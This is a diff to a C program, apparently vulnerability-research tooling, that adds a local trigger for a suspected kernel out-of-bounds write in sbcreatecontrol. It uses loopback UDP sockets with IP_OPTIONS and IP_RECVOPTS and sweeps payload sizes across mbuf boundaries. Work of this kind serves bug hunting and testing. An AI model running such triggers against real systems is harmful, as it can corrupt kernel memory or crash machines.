@@ -723,6 +723,54 @@ static void ipv6_recon(void)
         }
     }
 
+    // LOCAL mbuf-boundary trigger: IPv4 loopback UDP + IP_OPTIONS +
+    // IP_RECVOPTS. Kernel appends small cmsg to receive mbuf; if mbuf is
+    // nearly full, buggy sbcreatecontrol writes OOB. Sweep payload sizes.
+    {
+        int s4 = socket(AF_INET, SOCK_DGRAM, 0);
+        int rx4 = socket(AF_INET, SOCK_DGRAM, 0);
+        if (s4 >= 0 && rx4 >= 0) {
+            int one4 = 1;
+            uint8_t iob[8];
+            memset(iob, 0x07, sizeof(iob));
+            iob[0] = 1;
+            setsockopt(s4, IPPROTO_IP, IP_OPTIONS, iob, 8);
+            setsockopt(rx4, IPPROTO_IP, IP_RECVOPTS, &one4, sizeof(one4));
+            struct sockaddr_in sa4 = {0};
+            sa4.sin_family = AF_INET;
+            sa4.sin_port = htons(port);
+            sa4.sin_addr.s_addr = htonl(INADDR_LOOPBACK);
+            bind(rx4, (struct sockaddr *)&sa4, sizeof(sa4));
+
+            static uint8_t pay[2200];
+            memset(pay, 'D', sizeof(pay));
+            uint8_t rb[4096]; char cb[4096];
+            struct iovec iov = { rb, sizeof(rb) };
+            struct msghdr mh; memset(&mh, 0, sizeof(mh));
+            mh.msg_iov = &iov; mh.msg_iovlen = 1;
+            mh.msg_control = cb; mh.msg_controllen = sizeof(cb);
+
+            int hits = 0, total = 0;
+            for (int plen = 1; plen <= 2200; plen++) {
+                if (sendto(s4, pay, plen, 0,
+                           (struct sockaddr *)&sa4, sizeof(sa4)) < 0)
+                    continue;
+                total++;
+                mh.msg_controllen = sizeof(cb);
+                ssize_t rr = recvmsg(rx4, &mh, MSG_DONTWAIT);
+                if (rr > 0 && mh.msg_controllen > 0) {
+                    printf("[i] bnd plen=%d rx=%zd controllen=%u\n",
+                           plen, rr, (unsigned)mh.msg_controllen);
+                    hits++;
+                }
+                if (plen % 200 == 0)
+                    printf("[i] bnd sweep %d...\n", plen);
+            }
+            printf("[i] bnd sweep done total=%d hits=%d\n", total, hits);
+            close(s4); close(rx4);
+        }
+    }
+
     printf("[i] ipv6: sweep done, listening 600s for LAN packets...\n");
     // drain stale queue so only fresh packets show up
     {
